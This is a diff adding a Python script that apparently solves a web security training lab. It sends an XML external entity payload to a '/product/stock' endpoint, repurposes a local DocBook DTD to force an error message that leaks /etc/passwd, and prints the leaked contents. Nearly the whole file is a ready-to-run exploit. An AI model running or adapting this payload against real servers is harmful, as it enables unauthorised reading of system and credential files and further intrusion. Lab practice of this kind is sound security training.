@@ -1,0 +1,43 @@
+import re
+import requests
+
+session = requests.session()
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+stock_url = f"{base_url}/product/stock"
+
+
+xml_body = """<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE message [
+<!ENTITY % local_dtd SYSTEM "file:///usr/share/yelp/dtd/docbookx.dtd">
+<!ENTITY % ISOamso '
+<!ENTITY &#x25; file SYSTEM "file:///etc/passwd">
+<!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///nonexistent/&#x25;file;&#x27;>">
+&#x25;eval;
+&#x25;error;
+'>
+%local_dtd;
+]>
+<stockCheck>
+    <productId>1</productId>
+    <storeId>1</storeId>
+</stockCheck>"""
+
+try:
+    response = session.post(stock_url, data=xml_body.encode("utf-8"),
+                            headers={"Content-Type": "application/xml"}, timeout=15)
+except requests.RequestException as e:
+    print(f"[*] Request failed: {e}")
+    exit(1)
+
+print(f"[*] Stock check status: {response.status_code}")
+
+# The error message should contain the first line of /etc/passwd.
+if "root:" in response.text:
+    start = response.text.find("root:")
+    print("[*] /etc/passwd contents found in the error message:")
+    print(response.text[start:start + 500])
+else:
+    print("[*] /etc/passwd not found. Raw response:")
+    print(response.text[:800])
+
+print("[*] Check the lab banner to confirm it is solved.")
